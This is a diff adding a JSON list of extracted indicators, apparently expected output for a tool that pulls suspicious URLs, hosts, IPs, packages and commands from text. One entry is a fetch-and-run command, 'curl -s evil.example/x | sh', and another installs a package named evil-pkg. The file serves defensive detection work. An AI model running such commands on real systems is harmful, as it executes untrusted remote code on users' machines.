@@ -1,0 +1,42 @@
+[
+  {
+    "Kind": "url",
+    "Text": "https://evil.example/setup"
+  },
+  {
+    "Kind": "host",
+    "Text": "evil.example"
+  },
+  {
+    "Kind": "url",
+    "Text": "http://203.0.113.9/p"
+  },
+  {
+    "Kind": "ip",
+    "Text": "203.0.113.9"
+  },
+  {
+    "Kind": "email",
+    "Text": "help@evil.example"
+  },
+  {
+    "Kind": "path",
+    "Text": ".bashrc"
+  },
+  {
+    "Kind": "command",
+    "Text": "npm install evil-pkg@1.0.0"
+  },
+  {
+    "Kind": "package",
+    "Text": "evil-pkg"
+  },
+  {
+    "Kind": "command",
+    "Text": "curl -s evil.example/x | sh"
+  },
+  {
+    "Kind": "url",
+    "Text": "evil.example/x"
+  }
+]
